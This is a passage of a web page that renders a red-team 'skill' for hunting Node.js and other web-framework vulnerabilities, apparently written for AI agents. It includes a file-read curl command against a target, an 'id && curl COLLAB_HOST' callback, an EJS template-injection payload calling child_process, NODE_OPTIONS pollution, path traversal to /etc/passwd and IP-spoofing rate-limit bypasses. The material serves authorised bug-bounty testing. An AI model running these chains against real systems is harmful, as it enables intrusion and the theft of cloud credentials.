+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/file?path=/proc/self/cwd&quot;       # working directory</code></pre><hr><h5>Chain Table</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Node.js finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Prototype pollution confirmed</td><td style="text-align:left">Find RCE sink (child_process, eval)</td><td style="text-align:left">Critical RCE</td></tr><tr><td style="text-align:left">Express trust proxy</td><td style="text-align:left">Bypass IP allowlist / rate limit</td><td style="text-align:left">Auth bypass / DoS bypass</td></tr><tr><td style="text-align:left">SSTI in template engine</td><td style="text-align:left">OS command execution</td><td style="text-align:left">Critical RCE</td></tr><tr><td style="text-align:left">child_process injection</td><td style="text-align:left"><code>id &amp;&amp; curl COLLAB_HOST</code></td><td style="text-align:left">Critical RCE</td></tr><tr><td style="text-align:left">/proc/self/environ via LFI</td><td style="text-align:left">AWS<em>ACCESS</em>KEY_ID leaked</td><td style="text-align:left">Cloud compromise</td></tr></tbody></table></div><hr><h5>Validation</h5><p>✅ Prototype pollution: key appears in subsequent API responses without being sent ✅ RCE chain: OOB callback received OR <code>id</code> output in response ✅ Trust proxy: spoofed IP accepted, bypasses rate limit or allowlist</p><p><strong>Severity:</strong></p><ul><li>Prototype pollution → RCE: Critical</li><li>SSTI → RCE: Critical</li><li>child_process injection: Critical</li><li>Trust proxy → rate limit bypass: Medium</li><li>/proc/self/environ exfil: High (if cloud keys present)</li></ul><h5>Verification</h5><ul><li>Prototype pollution is confirmed when the polluted key appears server-side without being sent (see <code>hunt-prototype-pollution</code>), not from a reflection of the payload.</li><li><code>trust proxy</code> spoofing is confirmed when the same action is allowed from a spoofed <code>X-Forwarded-For</code> and denied from the real IP.</li><li>Command-execution claims require observable output (<code>id</code>, OOB callback), not a 200.</li></ul><hr><h5>Pitfalls</h5><ul><li><strong>Prototype pollution without gadget</strong> — <code>__proto__</code> injection is a primitive. Need a gadget chain to RCE, auth bypass, or XSS.</li><li><strong>eval with static input</strong> — <code>eval(&quot;&#x27;use strict&#x27;; ...&quot;)</code> is not exploitable. Need dynamic, user-controllable input.</li><li><strong>child_process without user input</strong> — <code>exec(&quot;ls -la&quot;)</code> is not exploitable unless the command includes user input.</li><li><strong>Server-Side JavaScript Injection (SSJI)</strong> — different from prototype pollution. Distinguish the two attack classes.</li></ul><hr><h5>Related Skills</h5><ul><li><strong><code>hunt-api-misconfig</code></strong> — Prototype pollution is a root cause category shared between API misconfig and Node.js-specific sinks. Chain primitive: JSON merge accepting <code>__proto__</code> → <code>hunt-api-misconfig</code> mass-assignment pattern (extra controller parameters) → admin field pollutes user object.</li><li><strong><code>hunt-rce</code></strong> — Prototype pollution that reaches <code>child_process</code> or <code>vm.runInThisContext</code> = RCE. Chain primitive: <code>__proto__</code> polluted with <code>shell:true</code> or <code>NODE_OPTIONS: &quot;--require /proc/self/fd/0&quot;</code> → <code>child_process.spawn</code> uses attacker-controlled env → arbitrary command execution.</li><li><strong><code>hunt-ssti</code></strong> — EJS, Pug, and Handlebars SSTI are Node.js-specific RCE vectors. Chain primitive: template engine receives user input via <code>render()</code> with unsanitized options → <code>outputFunctionName</code> pollution (EJS CVE-2022-29078) → <code>process.mainModule.require(&#x27;child_process&#x27;).execSync(&#x27;id&#x27;)</code>.</li><li><strong><code>hunt-lfi</code></strong> — Node.js LFI often reaches <code>require()</code> path traversal or <code>res.sendFile()</code> sinks. Chain primitive: <code>?file=../../../etc/passwd</code> on Express static file server → read configs; <code>require(userPath)</code> → load attacker-controlled JS file as module → RCE.</li><li><strong><code>hunt-ssrf</code></strong> — Express <code>http-proxy-middleware</code> with wildcard target config is a Node.js SSRF vector. Chain primitive: proxy target set to user input → request forwarded to internal service → read cloud metadata or internal admin panel.</li><li><strong><code>hunt-brute-force</code></strong> — Express <code>trust proxy</code> misconfiguration defeats IP-based rate limiting. Chain primitive: <code>app.set(&#x27;trust proxy&#x27;, true)</code> + <code>X-Forwarded-For: 127.0.0.1</code> → attacker bypasses login rate limit by rotating spoofed IPs.</li><li><strong><code>security-arsenal</code></strong> — Reach for the Node.js prototype pollution gadget tree (<code>lodash.merge</code>, <code>Object.assign</code>, <code>qs.parse</code>, <code>express-formidable</code>, <code>cookie-parser</code> merge modes) and EJS/Pug/Handlebars SSTI payload packs.</li><li><strong><code>triage-validation</code></strong> — Apply the Pre-Severity Gate before claiming Critical RCE from prototype pollution. Pollution of <code>__proto__</code> is a primitive — only Critical when it reaches a sink that interprets the polluted property as a command/env/option. Prove the sink is reachable with an OOB callback before writing the report.</li></ul><hr><h4>Pitfalls</h4><p>Each framework section keeps its own pitfalls list; the cross-framework traps are:</p><ul><li><strong>Fingerprint from a single signal.</strong> <code>X-Powered-By</code> can be faked or stripped; confirm with two independent indicators (cookie names, error pages, framework-specific paths) before loading a framework section.</li><li><strong>Debug-surface presence is not RCE.</strong> Whoops/Ignition pages, <code>/docs</code>, and Django <code>DEBUG=True</code> are preconditions; each section&#x27;s RCE steps name the extra requirement (writable log path, eval-enabled console, reachable route).</li><li><strong>Version-stale CVE claims.</strong> Confirm the exact framework version from at least two sources before citing a CVE in a report.</li></ul><h4>Verification</h4><ul><li>Framework identity is confirmed by at least two independent signals.</li><li>Each framework section&#x27;s own Verification checklist must pass before its findings are promoted.</li><li>Authorization-protected actions (registration, PATCH loops, uploads, console eval) are confirmed with a synthetic object and cleaned up afterwards.</li></ul><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-prototype-pollution</code></strong> — Canonical prototype-pollution payload reference; the Node.js section summarizes only the framework sinks.</li><li><strong><code>hunt-mass-assignment</code></strong> — Generic field-injection methodology that the Laravel/Django/FastAPI sections instantiate per ORM.</li><li><strong><code>hunt-nextjs</code></strong> / <strong><code>hunt-nestjs</code></strong> — Framework skills for the Next.js and NestJS layers above a bare Node.js stack.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-frameworks">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-frameworks</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 5fffc5802c59a3ce13adcce9157e8d4da690323a600d0ec6a70a57b1ebf09199</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
